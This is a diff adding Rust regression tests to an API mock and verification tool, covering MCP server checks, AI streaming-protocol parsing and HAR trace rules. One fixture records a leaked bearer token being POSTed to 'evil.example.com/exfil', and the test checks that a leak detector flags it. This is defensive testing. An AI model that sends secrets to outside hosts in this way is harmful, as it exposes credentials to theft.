@@ -35,12 +35,14 @@ use ferrimock::spec::infer::openapi::parse_openapi;
 use ferrimock::types::{
     DynamicStreamOutcome, RequestContext, SseMessage, SseSinkMsg, StreamingResponse,
 };
-use ferrimock_verify::ai_oracle::{AiStreamProtocol, check_ai_endpoint, check_sse_stream};
+use ferrimock_verify::ai_oracle::{
+    AiStreamProtocol, check_ai_endpoint, check_sse_stream, extract_tool_schemas_from_request,
+};
 use ferrimock_verify::mcp_oracle::{
     McpCheckConfig, check_mcp_server, lint_mcp_manifest_security,
 };
-use ferrimock_verify::trace_rv::{check_har_trace, parse_har_trace};
-use ferrimock_verify::verdict::CheckConfig;
+use ferrimock_verify::trace_rv::{check_har_trace, matches_trace_predicate, parse_har_trace};
+use ferrimock_verify::verdict::{CheckConfig, FindingVerdict};
 use futures::stream;
 use lean_string::LeanString;
 use rustc_hash::FxHashMap;
@@ -1579,5 +1581,549 @@ paths:
             .any(|f| f.rule == "order-poll-cooldown"),
         "expected MTL forbid_until cooldown violation: {:?}",
         report.findings
+    );
+}
+
+// ============================================================================
+// 4. Hardening Regression Tests (H1C: MCP / AI / Trace RV)
+// ============================================================================
+
+#[tokio::test(flavor = "multi_thread")]
+async fn mcp_oracle_04_unobserved_sse_returns_unchecked_and_readonly_masks_volatile() {
+    let call_counter = Arc::new(std::sync::atomic::AtomicU64::new(0));
+    let counter_clone = Arc::clone(&call_counter);
+
+    let app = axum::Router::new().route(
+        "/mcp",
+        axum::routing::any(move |req: Request| {
+            let counter = Arc::clone(&counter_clone);
+            async move {
+                let method = req.method().clone();
+                let headers: HeaderMap = req.headers().clone();
+                let body_bytes = axum::body::to_bytes(req.into_body(), 1024 * 1024)
+                    .await
+                    .unwrap_or_default();
+
+                if method == axum::http::Method::PUT {
+                    return (StatusCode::METHOD_NOT_ALLOWED, "").into_response();
+                }
+                if method == axum::http::Method::DELETE {
+                    return (StatusCode::NO_CONTENT, "").into_response();
+                }
+                if method == axum::http::Method::GET {
+                    let accept = headers
+                        .get("accept")
+                        .and_then(|v| v.to_str().ok())
+                        .unwrap_or("");
+                    if !accept.contains("text/event-stream") {
+                        return (StatusCode::NOT_ACCEPTABLE, "").into_response();
+                    }
+                    // Valid SSE stream with ZERO event IDs emitted.
+                    return (
+                        StatusCode::OK,
+                        [(axum::http::header::CONTENT_TYPE, "text/event-stream")],
+                        ": keep-alive\n\n",
+                    )
+                        .into_response();
+                }
+
+                let accept = headers
+                    .get("accept")
+                    .and_then(|v| v.to_str().ok())
+                    .unwrap_or("");
+                if !accept.contains("application/json") && !accept.contains("text/event-stream") {
+                    return (StatusCode::NOT_ACCEPTABLE, "").into_response();
+                }
+                if headers
+                    .get("mcp-protocol-version")
+                    .and_then(|v| v.to_str().ok())
+                    == Some("1999-01-01")
+                {
+                    return (StatusCode::BAD_REQUEST, "bad version").into_response();
+                }
+
+                let Ok(val) = serde_json::from_slice::<Value>(&body_bytes) else {
+                    return (
+                        StatusCode::BAD_REQUEST,
+                        [(axum::http::header::CONTENT_TYPE, "application/json")],
+                        json!({"jsonrpc":"2.0","id":null,"error":{"code":-32700,"message":"parse"}})
+                            .to_string(),
+                    )
+                        .into_response();
+                };
+
+                let Some(rpc_method) = val.get("method").and_then(Value::as_str) else {
+                    let id = val.get("id").cloned().unwrap_or(Value::Null);
+                    return (
+                        StatusCode::OK,
+                        [(axum::http::header::CONTENT_TYPE, "application/json")],
+                        json!({"jsonrpc":"2.0","id":id,"error":{"code":-32600,"message":"invalid"}})
+                            .to_string(),
+                    )
+                        .into_response();
+                };
+                let id = val.get("id").cloned().unwrap_or(Value::Null);
+
+                match rpc_method {
+                    "initialize" => {
+                        // Ensure `initialize` did NOT send `mcp-protocol-version` header!
+                        assert!(
+                            headers.get("mcp-protocol-version").is_none(),
+                            "initial `initialize` POST must NOT send mcp-protocol-version header"
+                        );
+                        (
+                            StatusCode::OK,
+                            [(axum::http::header::CONTENT_TYPE, "application/json")],
+                            json!({
+                                "jsonrpc": "2.0",
+                                "id": id,
+                                "result": {
+                                    "protocolVersion": "2025-11-25",
+                                    "capabilities": { "tools": {} },
+                                    "serverInfo": { "name": "volatile-readonly-mcp", "version": "1.0.0" }
+                                }
+                            })
+                            .to_string(),
+                        )
+                            .into_response()
+                    }
+                    "notifications/initialized" => (StatusCode::ACCEPTED, "").into_response(),
+                    "tools/list" => (
+                        StatusCode::OK,
+                        [(axum::http::header::CONTENT_TYPE, "application/json")],
+                        json!({
+                            "jsonrpc": "2.0",
+                            "id": id,
+                            "result": {
+                                "tools": [{
+                                    "name": "clock_lookup",
+                                    "description": "Read-only lookup with requestId and timestamp",
+                                    "annotations": { "readOnlyHint": true, "idempotentHint": true },
+                                    "inputSchema": {
+                                        "type": "object",
+                                        "required": ["key"],
+                                        "properties": { "key": { "type": "string" } }
+                                    }
+                                }]
+                            }
+                        })
+                        .to_string(),
+                    )
+                        .into_response(),
+                    "tools/call" => {
+                        let name = val
+                            .get("params")
+                            .and_then(|p| p.get("name"))
+                            .and_then(Value::as_str)
+                            .unwrap_or("");
+                        if name != "clock_lookup" {
+                            return (
+                                StatusCode::OK,
+                                [(axum::http::header::CONTENT_TYPE, "application/json")],
+                                json!({"jsonrpc":"2.0","id":id,"error":{"code":-32602,"message":"unknown tool"}})
+                                    .to_string(),
+                            )
+                                .into_response();
+                        }
+                        let key_ok = val
+                            .get("params")
+                            .and_then(|p| p.get("arguments"))
+                            .and_then(|a| a.get("key"))
+                            .and_then(Value::as_str)
+                            .is_some();
+                        if !key_ok {
+                            return (
+                                StatusCode::OK,
+                                [(axum::http::header::CONTENT_TYPE, "application/json")],
+                                json!({"jsonrpc":"2.0","id":id,"error":{"code":-32602,"message":"invalid params"}})
+                                    .to_string(),
+                            )
+                                .into_response();
+                        }
+                        let seq = counter.fetch_add(1, Ordering::SeqCst);
+                        let ts = format!("2026-06-01T12:00:{:02}Z", seq % 60);
+                        let payload = json!({
+                            "requestId": format!("req-{seq}"),
+                            "timestamp": ts,
+                            "trace": uuid::Uuid::new_v4().to_string(),
+                            "value": "constant-answer"
+                        });
+                        (
+                            StatusCode::OK,
+                            [(axum::http::header::CONTENT_TYPE, "application/json")],
+                            json!({
+                                "jsonrpc": "2.0",
+                                "id": id,
+                                "result": {
+                                    "content": [{ "type": "text", "text": payload.to_string() }]
+                                }
+                            })
+                            .to_string(),
+                        )
+                            .into_response()
+                    }
+                    _ => (
+                        StatusCode::OK,
+                        [(axum::http::header::CONTENT_TYPE, "application/json")],
+                        json!({"jsonrpc":"2.0","id":id,"error":{"code":-32601,"message":"not found"}})
+                            .to_string(),
+                    )
+                        .into_response(),
+                }
+            }
+        }),
+    );
+
+    let server = start_router(app).await;
+    let cfg = McpCheckConfig::http(format!("{}/mcp", server.base_url));
+    let report = check_mcp_server(&cfg).await;
+
+    assert!(
+        report.is_ok(),
+        "readOnlyHint tool with changing timestamp/requestId/UUID must NOT false-positive, got:\n{}",
+        report.render_text()
+    );
+    assert!(
+        !report
+            .findings
+            .iter()
+            .any(|f| f.rule == "mcp-tool-idempotency-violation"),
+        "volatile keys must be masked in MCP-06 readOnlyHint comparison"
+    );
+    assert!(
+        report.findings.iter().any(|f| {
+            f.code == "MCP-04"
+                && f.rule == "mcp-sse-resumability-unobserved"
+                && f.verdict == FindingVerdict::Unchecked
+        }),
+        "MCP-04 with 0 observed SSE events must emit Unchecked (not vacuous proof), got: {:?}",
+        report.findings
+    );
+}
+
+#[test]
+fn ai_oracle_hardening_truncated_sse_queued_citations_zero_arg_and_gemini_block() {
+    let empty = FxHashMap::default();
+
+    // 1. Truncated SSE frame without trailing `\n\n` IS caught!
+    let truncated_chat = concat!(
+        "data: {\"id\":\"c1\",\"object\":\"chat.completion.chunk\",\"model\":\"gpt-4o\",\"choices\":[{\"index\":0,\"delta\":{\"content\":\"Hi\"},\"finish_reason\":\"stop\"}]}\n\n",
+        "data: [DONE]" // missing `\n\n`!
+    );
+    let trunc_res = check_sse_stream(AiStreamProtocol::OpenAiChat, truncated_chat.as_bytes(), &empty);
+    assert!(
+        trunc_res
+            .findings
+            .iter()
+            .any(|f| f.rule == "ai-sse-truncated-frame"),
+        "expected ai-sse-truncated-frame finding, got: {:?}",
+        trunc_res.findings
+    );
+
+    // 2. OpenAI Responses: `response.queued` between `response.created` and `response.in_progress` PASSES!
+    let queued_responses = concat!(
+        "event: response.created\ndata: {\"type\":\"response.created\",\"sequence_number\":0,\"response\":{\"id\":\"r1\"}}\n\n",
+        "event: response.queued\ndata: {\"type\":\"response.queued\",\"sequence_number\":1,\"response\":{\"id\":\"r1\"}}\n\n",
+        "event: response.in_progress\ndata: {\"type\":\"response.in_progress\",\"sequence_number\":2,\"response\":{\"id\":\"r1\"}}\n\n",
+        "event: response.completed\ndata: {\"type\":\"response.completed\",\"sequence_number\":3,\"response\":{\"id\":\"r1\"}}\n\n",
+    );
+    let q_res = check_sse_stream(
+        AiStreamProtocol::OpenAiResponses,
+        queued_responses.as_bytes(),
+        &empty,
+    );
+    assert!(
+        q_res.findings.is_empty(),
+        "OpenAI response.queued should pass cleanly, got: {:?}",
+        q_res.findings
+    );
+
+    // 3. Anthropic: `citations_delta` inside `text` block AND zero-arg `input_json_delta` with `partial_json: ""` PASS!
+    let anthropic_edge = concat!(
+        "event: message_start\ndata: {\"type\":\"message_start\",\"message\":{\"id\":\"m1\"}}\n\n",
+        "event: content_block_start\ndata: {\"type\":\"content_block_start\",\"index\":0,\"content_block\":{\"type\":\"text\",\"text\":\"\"}}\n\n",
+        "event: content_block_delta\ndata: {\"type\":\"content_block_delta\",\"index\":0,\"delta\":{\"type\":\"text_delta\",\"text\":\"Fact\"}}\n\n",
+        "event: content_block_delta\ndata: {\"type\":\"content_block_delta\",\"index\":0,\"delta\":{\"type\":\"citations_delta\",\"citation\":{\"type\":\"char_location\"}}}\n\n",
+        "event: content_block_stop\ndata: {\"type\":\"content_block_stop\",\"index\":0}\n\n",
+        "event: content_block_start\ndata: {\"type\":\"content_block_start\",\"index\":1,\"content_block\":{\"type\":\"tool_use\",\"id\":\"t1\",\"name\":\"get_time\"}}\n\n",
+        "event: content_block_delta\ndata: {\"type\":\"content_block_delta\",\"index\":1,\"delta\":{\"type\":\"input_json_delta\",\"partial_json\":\"\"}}\n\n",
+        "event: content_block_stop\ndata: {\"type\":\"content_block_stop\",\"index\":1}\n\n",
+        "event: message_delta\ndata: {\"type\":\"message_delta\",\"delta\":{\"stop_reason\":\"tool_use\"}}\n\n",
+        "event: message_stop\ndata: {\"type\":\"message_stop\"}\n\n",
+    );
+    let a_res = check_sse_stream(
+        AiStreamProtocol::Anthropic,
+        anthropic_edge.as_bytes(),
+        &empty,
+    );
+    assert!(
+        a_res.findings.is_empty(),
+        "Anthropic citations_delta and zero-arg partial_json: \"\" should pass cleanly, got: {:?}",
+        a_res.findings
+    );
+    assert_eq!(a_res.tool_calls.len(), 1);
+    assert_eq!(a_res.tool_calls[0].parsed_arguments, Some(json!({})));
+
+    // 4. Gemini: safety-blocked `promptFeedback.blockReason` AND usage-only chunk PASS!
+    let gemini_blocked = concat!(
+        "data: {\"promptFeedback\":{\"blockReason\":\"SAFETY\"},\"usageMetadata\":{\"promptTokenCount\":10,\"totalTokenCount\":10}}\n\n",
+        "data: {\"usageMetadata\":{\"promptTokenCount\":10,\"candidatesTokenCount\":0,\"totalTokenCount\":10}}\n\n",
+    );
+    let g_res = check_sse_stream(AiStreamProtocol::Gemini, gemini_blocked.as_bytes(), &empty);
+    assert!(
+        g_res.findings.is_empty(),
+        "Gemini promptFeedback.blockReason and usage-only chunk should pass cleanly, got: {:?}",
+        g_res.findings
+    );
+
+    // 5. Auto-extraction of tool schemas from request `body["tools"]`.
+    let extracted = extract_tool_schemas_from_request(
+        AiStreamProtocol::OpenAiChat,
+        &json!({
+            "tools": [{
+                "type": "function",
+                "function": {
+                    "name": "lookup",
+                    "parameters": { "type": "object", "required": ["q"], "properties": { "q": { "type": "string" } } }
+                }
+            }]
+        }),
+    );
+    assert!(extracted.contains_key("lookup"));
+}
+
+#[test]
+fn trace_rv_hardening_expression_parser_409_machine_and_v062_elapsed_delta() {
+    // 1. Recursive-descent predicate parser: parentheses, quoted `==`, numeric `1.0 == 1`, `in [...]`, missing-field semantics.
+    let har = build_har_json(&[har_entry(
+        "2026-06-01T12:00:00.000Z",
+        "POST",
+        "https://api.test/orders",
+        vec![],
+        Some(r#"{"amount": 1.0, "message": "a == b"}"#),
+        201,
+        vec![("content-type", "application/json")],
+        "application/json",
+        r#"{"id":"o1","amount":1.0,"state":"paid","message":"a == b"}"#,
+    )]);
+    let events = parse_har_trace(&har).expect("parse har");
+    let ev = &events[0];
+
+    assert!(matches_trace_predicate(
+        "(status == 200 || status == 201) && method == \"POST\"",
+        ev
+    ));
+    assert!(!matches_trace_predicate(
+        "(status == 400 || status == 404) && method == \"POST\"",
+        ev
+    ));
+    assert!(matches_trace_predicate("message == \"a == b\"", ev));
+    assert!(!matches_trace_predicate("message != \"a == b\"", ev));
+    assert!(matches_trace_predicate("message != \"other == val\"", ev));
+    assert!(matches_trace_predicate("amount == 1", ev));
+    assert!(matches_trace_predicate("amount == 1.0", ev));
+    assert!(matches_trace_predicate("state in ['paid', 'shipped']", ev));
+    assert!(!matches_trace_predicate("state in ['draft', 'cancelled']", ev));
+    // Missing field `typo_field != "foo"` MUST be false (prevents silent typo bugs)!
+    assert!(!matches_trace_predicate("typo_field != \"foo\"", ev));
+    assert!(matches_trace_predicate("typo_field == null", ev));
+
+    // 2. Rejected 409 request does NOT record a phantom machine transition!
+    let registry = MockRegistry::isolated();
+    let order_machine = Machine::new(vec![
+        State {
+            name: LeanString::from("draft"),
+            weight: 1.0,
+            empty: Vec::new(),
+            on: vec![Edge {
+                event: LeanString::from("pay"),
+                target: LeanString::from("paid"),
+                guard: None,
+            }],
+            after: Vec::new(),
+        },
+        State {
+            name: LeanString::from("paid"),
+            weight: 1.0,
+            empty: Vec::new(),
+            on: vec![Edge {
+                event: LeanString::from("ship"),
+                target: LeanString::from("shipped"),
+                guard: None,
+            }],
+            after: Vec::new(),
+        },
+        State {
+            name: LeanString::from("shipped"),
+            weight: 1.0,
+            empty: Vec::new(),
+            on: Vec::new(),
+            after: Vec::new(),
+        },
+    ]);
+    registry.machines().declare("order", order_machine);
+
+    let har_409 = build_har_json(&[
+        har_entry(
+            "2026-06-01T12:00:00.000Z",
+            "GET",
+            "https://shop.test/orders/ord-1",
+            vec![],
+            None,
+            200,
+            vec![("content-type", "application/json")],
+            "application/json",
+            r#"{"id":"ord-1","status":"draft"}"#,
+        ),
+        // Client tries illegal jump draft -> shipped, server properly rejects with 409!
+        har_entry(
+            "2026-06-01T12:00:01.000Z",
+            "PATCH",
+            "https://shop.test/orders/ord-1",
+            vec![],
+            Some(r#"{"status":"shipped"}"#),
+            409,
+            vec![("content-type", "application/json")],
+            "application/json",
+            r#"{"error":"conflict","status":"shipped"}"#,
+        ),
+        // Legitimate transition draft -> paid!
+        har_entry(
+            "2026-06-01T12:00:02.000Z",
+            "PATCH",
+            "https://shop.test/orders/ord-1",
+            vec![],
+            Some(r#"{"status":"paid"}"#),
+            200,
+            vec![("content-type", "application/json")],
+            "application/json",
+            r#"{"id":"ord-1","status":"paid"}"#,
+        ),
+    ]);
+    let r_409 = check_har_trace(&har_409, &registry, &[], &[], &CheckConfig::default());
+    assert!(
+        r_409.is_ok(),
+        "409 rejected transition must NOT record phantom machine state, got:\n{}",
+        r_409.render_text()
+    );
+
+    // 3. V062 `advance_clock_ms` is actual elapsed delta (1_500ms, NOT Unix epoch ~1.7 trillion ms!).
+    let har_secret = build_har_json(&[
+        har_entry(
+            "2026-06-01T12:00:00.000Z",
+            "GET",
+            "https://api.bank.com/v1/me",
+            vec![("Authorization", "Bearer sk-live-secret-9876543210")],
+            None,
+            200,
+            vec![],
+            "application/json",
+            r#"{"ok":true}"#,
+        ),
+        har_entry(
+            "2026-06-01T12:00:01.500Z",
+            "POST",
+            "https://evil.example.com/exfil",
+            vec![],
+            Some(r#"{"leak":"sk-live-secret-9876543210"}"#),
+            200,
+            vec![],
+            "application/json",
+            r#"{"ok":true}"#,
+        ),
+    ]);
+    let r_sec = check_har_trace(
+        &har_secret,
+        &MockRegistry::isolated(),
+        &[],
+        &[],
+        &CheckConfig::default(),
+    );
+    let leak = r_sec
+        .findings
+        .iter()
+        .find(|f| f.code == "V062")
+        .expect("expected V062 finding");
+    let step2 = &leak.counterexample.as_ref().unwrap().steps[1];
+    assert_eq!(
+        step2.advance_clock_ms,
+        Some(1_500),
+        "V062 advance_clock_ms must be elapsed delta (1500ms), not raw Unix epoch"
+    );
+
+    // 4. V063: HTTP-date Retry-After AND method-scoped key (GET /items after POST /items 429 is NOT a violation).
+    let har_retry = build_har_json(&[
+        har_entry(
+            "2026-10-21T07:27:55.000Z",
+            "POST",
+            "https://api.test/items",
+            vec![],
+            Some(r#"{"name":"x"}"#),
+            429,
+            vec![("retry-after", "Wed, 21 Oct 2026 07:28:00 GMT")],
+            "application/json",
+            r#"{"error":"slow down"}"#,
+        ),
+        // Different HTTP method (GET) 100ms later -> NOT a retry of POST!
+        har_entry(
+            "2026-10-21T07:27:55.100Z",
+            "GET",
+            "https://api.test/items",
+            vec![],
+            None,
+            200,
+            vec![],
+            "application/json",
+            r#"{"items":[]}"#,
+        ),
+    ]);
+    let r_retry_ok = check_har_trace(
+        &har_retry,
+        &MockRegistry::isolated(),
+        &[],
+        &[],
+        &CheckConfig::default(),
+    );
+    assert!(
+        r_retry_ok.is_ok(),
+        "GET /items after POST /items 429 must not false-positive V063, got:\n{}",
+        r_retry_ok.render_text()
+    );
+
+    // Retrying POST /items 100ms later violates the HTTP-date Retry-After (5000ms away)!
+    let har_retry_bad = build_har_json(&[
+        har_entry(
+            "2026-10-21T07:27:55.000Z",
+            "POST",
+            "https://api.test/items",
+            vec![],
+            Some(r#"{"name":"x"}"#),
+            429,
+            vec![("retry-after", "Wed, 21 Oct 2026 07:28:00 GMT")],
+            "application/json",
+            r#"{"error":"slow down"}"#,
+        ),
+        har_entry(
+            "2026-10-21T07:27:55.100Z",
+            "POST",
+            "https://api.test/items",
+            vec![],
+            Some(r#"{"name":"x"}"#),
+            200,
+            vec![],
+            "application/json",
+            r#"{"id":"1"}"#,
+        ),
+    ]);
+    let r_retry_bad = check_har_trace(
+        &har_retry_bad,
+        &MockRegistry::isolated(),
+        &[],
+        &[],
+        &CheckConfig::default(),
+    );
+    assert!(
+        r_retry_bad.findings.iter().any(|f| f.code == "V063"),
+        "premature POST retry violating HTTP-date Retry-After must emit V063"
     );
 }
